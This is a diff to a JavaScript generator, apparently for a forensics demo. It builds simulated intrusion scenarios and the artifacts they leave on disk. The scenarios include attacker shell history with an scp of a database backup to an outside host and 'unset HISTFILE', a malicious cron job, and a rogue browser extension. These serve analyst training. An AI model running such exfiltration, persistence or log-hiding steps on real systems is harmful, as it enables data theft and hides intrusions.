@@ -243,7 +243,7 @@ window.JEB_SAMPLE = (() => {
 
   const STORIES = [
     {
-      id: "paste", title: "A pasted command (ClickFix)", days: "3 to 5 March",
+      id: "paste", title: "A pasted command (ClickFix)", days: "3 to 5 March", tag: "Pasted command",
       line: "A fake human-check page has someone paste a command. Saved passwords go first, then the staff files.",
       took: [5, 22, /\\(HR|Payroll)\\/],
       steps: [
@@ -278,6 +278,7 @@ window.JEB_SAMPLE = (() => {
       left(x) {
         const tool = "C:\\Users\\Public\\rclone.exe", conf = `C:\\${home(J)}\\.config\\rclone\\rclone.conf`;
         pasted(x, 3);
+        x.extension(J, { id: "abcdefghijklmnopabcdefghijklmnop", name: "SafeSearch Helper", version: "1.2", t: at(3, "14:07:52"), location: 6, update: "https://files.example.net/updates.xml", rights: ["cookies", "webRequest"], sites: ["<all_urls>"] });
         x.user(J).hand.push("cmd.exe", "powershell.exe", "rclone.exe");
         looked(x, J, 4, "21:10");
         x.visit(J, at(5, "22:27:40"), "https://rclone.org/downloads/", "Rclone downloads");
@@ -293,7 +294,7 @@ window.JEB_SAMPLE = (() => {
       },
     },
     {
-      id: "webshell", title: "A web site with a hole in it (IIS, ASPX web shell)", days: "7 to 9 March",
+      id: "webshell", title: "A web site with a hole in it (IIS, ASPX web shell)", days: "7 to 9 March", tag: "Web shell",
       line: "The staff web site takes a file it should not. A script page gives a stranger a command line on the server.",
       took: [9, 0, /\\Customers\\/],
       steps: [
@@ -350,7 +351,7 @@ window.JEB_SAMPLE = (() => {
       },
     },
     {
-      id: "rdp", title: "Remote Desktop open to the internet", days: "15 March",
+      id: "rdp", title: "Remote Desktop open to the internet", days: "15 March", tag: "Remote Desktop",
       line: "An old account with a weak password is guessed. One night, start to finish, ending with the logs cleared.",
       took: [15, 4, /\\(HR|Payroll|Finance\\Bank)\\/],
       steps: [
@@ -407,7 +408,7 @@ window.JEB_SAMPLE = (() => {
       },
     },
     {
-      id: "vpn", title: "A stolen VPN password (FortiGate)", days: "10 to 12 March",
+      id: "vpn", title: "A stolen VPN password (FortiGate)", days: "10 to 12 March", tag: "Stolen password",
       line: "Someone signs in to the firewall's VPN as a member of staff. The firewall keeps its own logs, so this drive only shows what came next.",
       took: [11, 22, /\\(HR|Payroll|Finance)\\/],
       steps: [
@@ -466,7 +467,7 @@ window.JEB_SAMPLE = (() => {
       },
     },
     {
-      id: "teamviewer", title: "TeamViewer left with a weak password", days: "20 to 21 March",
+      id: "teamviewer", title: "TeamViewer left with a weak password", days: "20 to 21 March", tag: "Remote support tool",
       line: "The IT supplier's TeamViewer has been here since 2024. One Friday night someone else uses it.",
       took: [21, 0, /\\(HR|Payroll|Finance\\Bank)\\/],
       steps: [
@@ -514,7 +515,7 @@ window.JEB_SAMPLE = (() => {
       },
     },
     {
-      id: "screenconnect", title: "A fake invoice that installs ScreenConnect", days: "16 to 18 March",
+      id: "screenconnect", title: "A fake invoice that installs ScreenConnect", days: "16 to 18 March", tag: "Fake invoice",
       line: "An email attachment is a remote support tool pointed at someone else's server. Everything after is done through it.",
       took: [18, 22, /\\(Customers|Finance\\Bank)\\/],
       steps: [
@@ -569,7 +570,7 @@ window.JEB_SAMPLE = (() => {
       },
     },
     {
-      id: "full", title: "The long one: two weeks, everything at once", days: "2 to 20 March",
+      id: "full", title: "The long one: two weeks, everything at once", days: "2 to 20 March", tag: "Everything at once",
       line: "A pasted command, a remote control tool, passwords, other servers, ways back in, packing, sending and clearing up. Nearly every kind of finding is in it.",
       took: [12, 22, /\\(HR|Payroll|Finance\\Bank)\\/],
       steps: [
@@ -685,6 +686,7 @@ window.JEB_SAMPLE = (() => {
         const pub = "C:\\Users\\Public\\", any = "C:\\Program Files (x86)\\AnyDesk\\AnyDesk.exe", support = "C:\\Program Files (x86)\\ScreenConnect Client (a1b2c3d4e5f6a7b8)\\";
         const conf = `C:\\${home(J)}\\.config\\rclone\\rclone.conf`, mega = `C:\\${local(J)}\\MEGAsync\\`, update = `C:\\${roam(J)}\\update.exe`, intel = "C:\\ProgramData\\Intel\\svchost.exe", java = "C:\\ProgramData\\Oracle\\Java\\jusched.exe", python = `C:\\${local(J)}\\WPy64-31180\\python\\pythonw.exe`;
         pasted(x, 2);
+        x.extension(J, { id: "abcdefghijklmnopabcdefghijklmnop", name: "SafeSearch Helper", version: "1.2", t: at(2, "14:01:20"), location: 6, update: "https://files.example.net/updates.xml", rights: ["cookies", "webRequest"], sites: ["<all_urls>"] });
         x.user(J).hand.push("cmd.exe", "powershell.exe", "anydesk.exe", "adfind.exe", "sharphound.exe", "mimikatz.exe", "mstsc.exe", "ngrok.exe", "7z.exe", "winrar.exe", "megasync.exe", "rclone.exe");
         x.user(A).hand.push("winscp.exe");
         // Wednesday 4 March: AnyDesk. The first call is turned away, the second let in.
@@ -779,7 +781,7 @@ window.JEB_SAMPLE = (() => {
     // ---- The stories below are modelled on real intrusions of 2025 and 2026. Names, addresses and times are made up.
     // They come after "full", so the seven above keep their random numbers.
     {
-      id: "nemesiis", title: "One web request, then ransomware (NemesIIS)", days: "11 to 12 March",
+      id: "nemesiis", title: "One web request, then ransomware (NemesIIS)", days: "11 to 12 March", tag: "Ransomware",
       line: "A flaw in ASP.NET lets one request run a program. Nothing is uploaded and nobody signs in. Modelled on reports of NemesIIS (CVE-2026-142748), December 2026.",
       took: [12, 0, /^$/],
       steps: [
@@ -833,7 +835,7 @@ window.JEB_SAMPLE = (() => {
       },
     },
     {
-      id: "installer", title: "A searched-for admin tool, then the domain (Akira)", days: "16 to 17 March",
+      id: "installer", title: "A searched-for admin tool, then the domain (Akira)", days: "16 to 17 March", tag: "Fake download",
       line: "An administrator searches for a tool and takes it from a lookalike site. This server is also the domain controller. Modelled on reports of Bumblebee and Akira, 2025 and 2026.",
       took: [17, 11, /\\(HR|Payroll|Finance)\\/],
       steps: [
@@ -911,7 +913,7 @@ window.JEB_SAMPLE = (() => {
     },
     // This one joins two reported campaigns. No report said what starts the program again, so here nothing does.
     {
-      id: "helpdesk", title: "IT support calls on Teams (Quick Assist)", days: "19 March",
+      id: "helpdesk", title: "IT support calls on Teams (Quick Assist)", days: "19 March", tag: "Fake IT support",
       line: "A flood of mail, then a helpful call from \"IT\". Nobody breaks in: a person is talked into giving control. Modelled on reports of Teams calls, 2025 and 2026.",
       took: [19, 10, /^$/],
       steps: [
@@ -927,6 +929,7 @@ window.JEB_SAMPLE = (() => {
         const QA = "Program Files\\WindowsApps\\MicrosoftCorporationII.QuickAssist_2.0.32.0_x64__8wekyb3d8bbwe", APP = local(S) + "\\Microsoft\\CrossDeviceService";
         server({ end: 20 });
         add(QA, "QuickAssist.exe", 12e5, "2025-08-08 10:00:00");
+        add(local(S) + "\\Temp\\QuickAssist\\EBWebView\\Default", "History", 160e3, d(3, "14:02:10"), d(19, "10:47:40"));
         // The help desk used Quick Assist on 3 March too, and Teams and Phone Link update themselves inside the profile.
         ran("quickassist.exe", d(3, "14:02:00"), d(19, "10:14:05"));
         add(local(S) + "\\Microsoft\\WindowsApps", "ms-teams.exe", 3e5, "2025-05-05 09:00:00", d(12, "08:41:00"));
@@ -944,11 +947,13 @@ window.JEB_SAMPLE = (() => {
         x.actor = S;
         x.user(S).hand.push("quickassist.exe", "crossdeviceservice.exe");
         x.process(at(3, "14:02:00"), S, qa, `"${qa}"`, DESKTOP);
+        x.assist(S, at(3, "14:03:10"), at(3, "14:19:00"));
         x.visit(S, at(19, "10:00:40"), "https://mail.example.com/inbox", "Inbox (487) - Confirm your subscription");
         x.sent(edge, S, at(19, "10:00:00"), at(19, "10:12:00"), 2e6, 9e7);
         x.sent("C:\\Program Files\\Microsoft Office\\root\\Office16\\outlook.exe", S, at(19, "10:00:00"), at(19, "10:30:00"), 1e6, 24e7);
         x.process(at(19, "10:14:05"), S, qa, `"${qa}"`, DESKTOP);
         x.sent(qa, S, at(19, "10:14:10"), at(19, "10:48:00"), 2.1e8, 14e6);
+        x.assist(S, at(19, "10:15:20"), at(19, "10:47:40"));
         x.visit(S, at(19, "10:17:20"), "https://mail-filter.example.net/sso", "Example Ltd - Sign in to update your mail filter");
         x.visit(S, at(19, "10:19:30"), "https://mail-filter.example.net/done", "Mail filter updated - install the fix");
         x.got(S, at(19, "10:19:44"), "https://mail-filter.example.net/files/Update.msi", 48e6);
@@ -961,7 +966,7 @@ window.JEB_SAMPLE = (() => {
       },
     },
     {
-      id: "package", title: "A developer's package install (npm)", days: "24 to 25 March",
+      id: "package", title: "A developer's package install (npm)", days: "24 to 25 March", tag: "Poisoned package",
       line: "A library the project uses was published with something extra for a few hours. An ordinary install runs it. Modelled on reports of the npm axios compromise, March 2026.",
       took: [24, 8, /^$/],
       steps: [
@@ -1024,7 +1029,7 @@ window.JEB_SAMPLE = (() => {
       },
     },
     {
-      id: "backup", title: "A VPN sign-in, then the backups (Akira)", days: "22 March",
+      id: "backup", title: "A VPN sign-in, then the backups (Akira)", days: "22 March", tag: "Ransomware",
       line: "An account the firewall uses is signed in with from the VPN, on the backup server. Passwords, copies out, then nothing left to restore. Modelled on reports of SonicWall and Akira, 2025.",
       took: [22, 2, /\\(HR|Payroll|Finance)\\/],
       steps: [
@@ -1091,7 +1096,7 @@ window.JEB_SAMPLE = (() => {
       },
     },
     {
-      id: "sqli", title: "A search box that talks to the database (SQL injection)", days: "13 to 14 March",
+      id: "sqli", title: "A search box that talks to the database (SQL injection)", days: "13 to 14 March", tag: "SQL injection",
       line: "Words typed into the staff web site's search reach SQL Server as orders, and the database is told to run programs. Modelled on public reports of SQL injection attacks in general.",
       took: [13, 23, /\\(Customers|Finance)\\/],
       steps: [
@@ -1156,7 +1161,7 @@ window.JEB_SAMPLE = (() => {
     },
     // The next two are not the Windows drive: each has ``nix`` in place of ``tell`` and ``left``.
     {
-      id: "roller", title: "A blog that runs commands (Apache Roller)", days: "14 to 15 December", linux: true,
+      id: "roller", title: "A blog that runs commands (Apache Roller)", days: "14 to 15 December", tag: "Linux server", linux: true,
       line: "A flaw in a Linux blog server lets one request run commands. Then come a miner, a password used again and a new administrator. Modelled on reports of attacks on Apache Roller (CVE-2026-129448), November 2026.",
       steps: [
         ["Mon 14 Dec, 03:05", "An address outside reads the blog, then sends data to its XML-RPC page, roller-services/xmlrpc, where the flaw is. The server answers 500, then 200. The log keeps no more than that."],
@@ -1236,13 +1241,14 @@ window.JEB_SAMPLE = (() => {
             typed(10, "09:03:00", "sudo apt update"), typed(10, "09:05:00", "sudo systemctl restart tomcat"), typed(11, "09:10:00", "df -h"), typed(12, "09:08:00", "tail -n 50 /var/log/nginx/error.log"), typed(13, "09:12:00", "ls -l /var/backups/blog"),
             typed(15, "02:10:40", "id"), typed(15, "02:11:02", "sudo -l"), typed(15, "02:12:30", "cat /opt/tomcat/webapps/roller/WEB-INF/classes/roller-custom.properties"),
             typed(15, "02:22:10", "ssh m.madeup@10.0.0.20"), typed(15, "02:31:00", "scp m.madeup@10.0.0.20:/var/backups/roller.sql.gz drop@203.0.113.60:in/"), typed(15, "02:40:55", "unset HISTFILE")] })]);
+          logs.push(["var/spool/cron/crontabs/tomcat", lines(["# DO NOT EDIT THIS FILE - edit the master and reinstall.", "*/15 * * * * /tmp/.x/kworker"])]);
           logs.push(["root/.ssh/authorized_keys", lines(["ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAImadeupkeyformadeuptest backup@example.net", "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAImadeupkeythatwasaddedlater support@example.net"])]);
         }
         return { list, logs };
       },
     },
     {
-      id: "esxi", title: "The host under the servers (ESXi)", days: "18 March", linux: true,
+      id: "esxi", title: "The host under the servers (ESXi)", days: "18 March", tag: "VMware ESXi", linux: true,
       line: "Somebody with the root password of the host that runs the other servers switches them off and locks their disks. Modelled on public reports of ransomware against VMware ESXi in general.",
       steps: [
         ["Wed 18 Mar, 01:38", "root signs in to the host's web page from 10.0.0.31, a workstation inside, and SSH is switched on."],
@@ -1597,7 +1603,7 @@ window.JEB_SAMPLE = (() => {
     const windows = { SubjectUserSid: sid(SIDS.SYSTEM), SubjectUserName: "FS01$", SubjectDomainName: "EXAMPLE", SubjectLogonId: hex64(0x3e7) };
     const audit = (id, t, data) => event("Security", { id, t, provider: AUDIT, level: 0, data });
 
-    const system = {}, software = {}, sam = {}, users = new Map(), webs = new Map(), typedIn = new Map(), usage = [], startup = new Map(), devices = [], services = [], still = [];
+    const system = {}, software = {}, sam = {}, users = new Map(), webs = new Map(), added = [], helped = new Map(), typedIn = new Map(), usage = [], startup = new Map(), devices = [], services = [], still = [];
     let wiped = 0;
     // What the collector would say is still set to run: what a story left first, and the ordinary ones after it.
     const REMOTE = /anydesk|screenconnect|atera/i, HIDDEN = /^(?:C:\\(?:ProgramData|Users|Windows\\Temp)\\)/i;
@@ -1746,6 +1752,13 @@ window.JEB_SAMPLE = (() => {
       },
       web(who) { if (!webs.has(who)) webs.set(who, { visits: [], searches: [], downloads: [] }); return webs.get(who); },
       visit(who, t, url, title) { x.web(who).visits.push({ t, url, title }); },
+      // A session of Quick Assist, which keeps a history of its own pages.
+      assist(who, from, to) {
+        if (!helped.has(who)) helped.set(who, []);
+        for (const [t, page] of [[from - 40, "roleselection"], [from, "screenshare"], [to, "status/ended"]]) helped.get(who).push({ t, url: "https://remoteassistance.support.services.microsoft.com/" + page, title: "Quick Assist" });
+      },
+      // One that came with a policy or a program, and is kept up to date from the intruder's own address.
+      extension(who, given) { added.push([who, given]); },
       search(who, t, term) { const url = "https://search.example.com/?q=" + encodeURIComponent(term); x.web(who).searches.push({ t, term, url }); x.visit(who, t, url, term + " - Search"); },
       got(who, t, url, size, danger = 0, name = url.split("/").pop()) { x.web(who).downloads.push({ t, path: `C:\\${home(who)}\\Downloads\\${name}`, url, size, danger, end: t + 6 }); },
       // ---- what went out. SRUM has a row for each hour, so an amount is shared out by how much of the hour it had.
@@ -1803,7 +1816,7 @@ window.JEB_SAMPLE = (() => {
     // ---- shortcuts, and what the registry keeps of the same folders and files
     const target = (path) => (x.shares ? { target: "\\\\FS01\\" + path, share: "\\\\FS01\\" + path.split("\\")[0] } : { target: "C:\\Example Ltd\\" + path });
     const walk = (path) => { const [top, ...rest] = path.split("\\"); return x.shares ? ["Network", "\\\\FS01\\" + top, ...rest] : ["This PC", "C:\\", "Example Ltd", top, ...rest]; };
-    const jump = [], bags = new Map(), documents = new Map(), of = (map, who) => map.get(who) || map.set(who, []).get(who);
+    const jump = [], bags = new Map(), documents = new Map(), shown = new Map(), of = (map, who) => map.get(who) || map.set(who, []).get(who);
     for (const r of all) {
       if (!r.name.endsWith(".lnk")) continue;
       const name = r.name.slice(0, -4), t = seconds(r.created), folder = SHARED[name], who = r.folder.endsWith("\\Recent") ? r.folder.split("\\")[1] : "";
@@ -1815,6 +1828,7 @@ window.JEB_SAMPLE = (() => {
         const doc = (byName.get(name.toLowerCase()) || []).find((o) => o.folder.startsWith("Example Ltd\\")), path = doc ? doc.folder.slice(12) + "\\" + name : name.startsWith("passwords") ? "IT\\Admin\\" + name : "";
         to = { ...(path ? target(path) : { target: `C:\\${home(who)}\\Documents\\${name}.docx` }), size: doc ? Math.round(doc.bytes) : 31e3, created: doc ? seconds(doc.created) : t - 9e5, modified: doc ? seconds(doc.changed) : t - 9e5, accessed: t };
         if (path) jump.push({ ...to, who, path: to.target, t, count: 1, machine: "fs01" });
+        of(shown, who).push({ t, url: (to.target.startsWith("\\\\") ? "file:" : "file:///") + encodeURI(to.target.replaceAll("\\", "/")).replaceAll("#", "%23") });
       }
       if (to && links) put(r.folder, r.name, links.shortcut({ machine: "fs01", ...to }));
       if (!who || r.created < "2026-03-01") continue;
@@ -1907,7 +1921,10 @@ window.JEB_SAMPLE = (() => {
     const own = (name, content) => out.push({ file: new File([content], name.split("/").pop()), path: name });
     own("collection.json", JSON.stringify({ tool: "trawl-collect", version: "made up", startedUtc: stampOf(ends).replace(" ", "T") + "Z", elevated: true, files: [], looked: [], notCollected: [], errors: [], notes: [] }));
     own("Live/persistence.csv", [["Rank", "Kind", "Name", "Runs", "Where", "Account", "SetUpUtc", "Signed", "Running", "Why", "TurnOff"], ...still.sort((a, b) => (a[0] === "first" ? 0 : 1) - (b[0] === "first" ? 0 : 1) || (a[6] < b[6] ? -1 : 1))].map((r) => r.map(cell).join(",")).join("\r\n") + "\r\n");
+    if (browser && browser.settings) for (const who of webs.keys()) put(local(who) + "\\Google\\Chrome\\User Data\\Default", "Secure Preferences", browser.settings([
+      { id: "ponmlkjihgfedcbaponmlkjihgfedcba", name: "Example Notes", version: "3.0", t: seconds("2023-08-08 10:00:00"), rights: ["storage"] }, ...added.filter(([one]) => one === who).map(([, x]) => x)]));
     if (browser) for (const [who, web] of webs) put(local(who) + "\\Google\\Chrome\\User Data\\Default", "History", browser.chrome({ visits: inOrder(web.visits), searches: inOrder(web.searches), downloads: inOrder(web.downloads) }));
+    if (browser) for (const [who, visits] of helped) put(local(who) + "\\Temp\\QuickAssist\\EBWebView\\Default", "History", browser.chrome({ visits: inOrder(visits) }));
     if (text) {
       put("Program Files\\TeamViewer", "Connections_incoming.txt", text.teamviewerIn(inOrder(x.viewer)));
       put(W + "\\INF", "setupapi.dev.log", text.setupLog(inOrder([{ t: printer, id: "USBPRINT\\ExamplePrinter\\7&1a2b3c4d&0&USB001" }, ...devices])));
@@ -1916,6 +1933,10 @@ window.JEB_SAMPLE = (() => {
     if (srum) try {
       put(SYS + "\\sru", "SRUDB.dat", srum.database({ usage: inOrder(usage), connections: [{ t: ends, start: seconds("2026-03-01 07:01:00") }] }));
     } catch (e) { console.warn("The demo's SRUM database could not be written.", e); }
+    // Windows' own web history has the files each person opened in File Explorer, though nobody here uses Internet Explorer.
+    if (srum && srum.webcache) try {
+      for (const [who, files] of shown) put(local(who) + "\\Microsoft\\Windows\\WebCache", "WebCacheV01.dat", srum.webcache({ user: who, history: inOrder(files).slice(-srum.room.webcache.history) }));
+    } catch (e) { console.warn("The demo's web cache could not be written.", e); }
     // User Access Logging goes back to the start of the year, far longer than the event logs: the staff on every
     // working day, each from their own machine, and that machine's own account beside them.
     if (srum && srum.ual) try {
@@ -2028,7 +2049,7 @@ window.JEB_SAMPLE = (() => {
   }
   // A test's own case beside these: tools/ai_test/case.js makes one from a file of plain records.
   const beside = (make) => STORIES.push({ took: [2, 0, /^$/], steps: [], hidden: true, line: "", title: "A case", ...make({ server, add, ran, ranAt, lock, profile, home, local, roam, seconds, stampOf, RECENT_LIST, SHARED, PLACES, SIDS }) });
-  return { beside, cells: [...cells.values()], stories: STORIES.filter((s) => !s.hidden).map(({ id, title, days, line, steps }) => ({ id, title, days, line, steps })), file, collection };
+  return { beside, cells: [...cells.values()], stories: STORIES.filter((s) => !s.hidden).map(({ id, title, tag, days, line, steps }) => ({ id, title, tag, days, line, steps })), file, collection };
   // kit]
   // pii: return {
   // pii:   cells: [...cells.values()],
